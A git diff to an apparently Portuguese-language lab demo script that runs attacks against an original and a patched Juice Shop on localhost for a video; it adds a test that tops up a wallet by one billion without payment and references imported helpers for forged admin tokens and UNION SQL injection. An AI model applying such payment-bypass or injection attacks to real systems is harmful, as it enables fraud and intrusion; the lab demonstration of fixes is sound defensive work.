@@ -1,7 +1,7 @@
 // Demonstração para o vídeo: os mesmos ataques contra o Juice Shop ORIGINAL e o CORRIGIDO, lado a lado.
 // Uso (com as duas cópias no ar, ver RELATORIO.md): node lab/demo.mjs
 // Alvos: ORIGINAL_URL (padrão http://127.0.0.1:3000) e CORRIGIDO_URL (padrão http://127.0.0.1:3001).
-import { abrirCarteira, alvoLocal, buscar, chaveDaCarteiraVazada, listarUsuarios, login, tokenDeAdminForjado, UNION_USUARIOS } from './ataques.mjs';
+import { abrirCarteira, alvoLocal, buscar, chaveDaCarteiraVazada, contaDeTesteComCartao, listarUsuarios, login, tokenDeAdminForjado, UNION_USUARIOS } from './ataques.mjs';
 
 const ALVOS = [
   ['ORIGINAL', alvoLocal(process.env.ORIGINAL_URL ?? 'http://127.0.0.1:3000')],
@@ -45,6 +45,17 @@ const ATAQUES = [
     async rodar(base) {
       const r = await abrirCarteira(base, chaveDaCarteiraVazada());
       return /"success":true/.test(r.body) ? [true, 'CARTEIRA ABERTA (NFT Takeover)'] : [false, `recusada (HTTP ${r.status})`];
+    },
+  },
+  {
+    titulo: '04 · Recarga de 1 bilhão na carteira, sem pagar (conta de teste nova)',
+    async rodar(base) {
+      const conta = await contaDeTesteComCartao(base);
+      const r = await conta.recarregar(1_000_000_000);
+      const saldo = await conta.saldo();
+      return saldo >= 1_000_000_000
+        ? [true, `SALDO CRIADO DO NADA: ${saldo.toLocaleString('pt-BR')}`]
+        : [false, `recusada (HTTP ${r.status}), saldo ${saldo}`];
     },
   },
 ];
